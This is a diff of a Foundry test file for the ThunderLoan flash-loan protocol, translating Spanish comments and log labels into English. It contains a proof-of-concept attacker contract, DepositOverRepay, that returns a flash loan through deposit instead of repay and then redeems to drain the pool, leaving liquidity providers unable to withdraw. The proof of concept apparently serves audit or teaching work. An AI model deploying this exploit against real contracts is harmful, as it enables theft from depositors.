@@ -120,7 +120,7 @@ contract ThunderLoanTest is BaseTest {
         uint256 fee = thunderLoan.getCalculatedFee(tokenA, amountToBorrow);
 
         DepositOverRepay attacker = new DepositOverRepay(address(thunderLoan));
-        tokenA.mint(address(attacker), fee); // el atacante solo aporta la fee
+        tokenA.mint(address(attacker), fee); // the attacker only provides the fee
 
         AssetToken assetToken = thunderLoan.getAssetFromToken(tokenA);
         uint256 poolBefore = tokenA.balanceOf(address(assetToken));
@@ -130,14 +130,14 @@ contract ThunderLoanTest is BaseTest {
         attacker.redeemMoney();
         vm.stopPrank();
 
-        console.log("Atacante aporto (fee):     ", fee);
+        console.log("Attacker contributed (fee):", fee);
         console.log(
-            "Atacante termina con:      ",
+            "Attacker ends with:        ",
             tokenA.balanceOf(address(attacker))
         );
-        console.log("AssetToken antes:          ", poolBefore);
+        console.log("AssetToken before:         ", poolBefore);
         console.log(
-            "AssetToken despues:        ",
+            "AssetToken after:          ",
             tokenA.balanceOf(address(assetToken))
         );
 
@@ -157,12 +157,12 @@ contract ThunderLoanTest is BaseTest {
             assetToken.EXCHANGE_RATE_PRECISION();
         uint256 held = tokenA.balanceOf(address(assetToken));
 
-        console.log("AssetTokens del LP:            ", lpAssetTokens);
+        console.log("LP AssetTokens:                ", lpAssetTokens);
         console.log("Exchange rate:                 ", rate);
-        console.log("Lo que redeem intentara enviar:", owed);
-        console.log("Subyacente real en AssetToken: ", held);
+        console.log("Amount redeem will try to send:", owed);
+        console.log("Actual underlying in AssetToken:", held);
 
-        assertGt(owed, held); // la contabilidad promete mas de lo que hay
+        assertGt(owed, held); // accounting promises more than it holds
 
         vm.prank(liquidityProvider);
         vm.expectRevert("ERC20: transfer amount exceeds balance");
@@ -226,7 +226,7 @@ contract DepositOverRepay {
         bytes calldata
     ) external returns (bool) {
         s_token = IERC20(token);
-        // "Devuelve" el préstamo con deposit en lugar de repay
+        // "Repays" the loan with deposit instead of repay
         IERC20(token).approve(address(thunderLoan), amount + fee);
         thunderLoan.deposit(IERC20(token), amount + fee);
         return true;
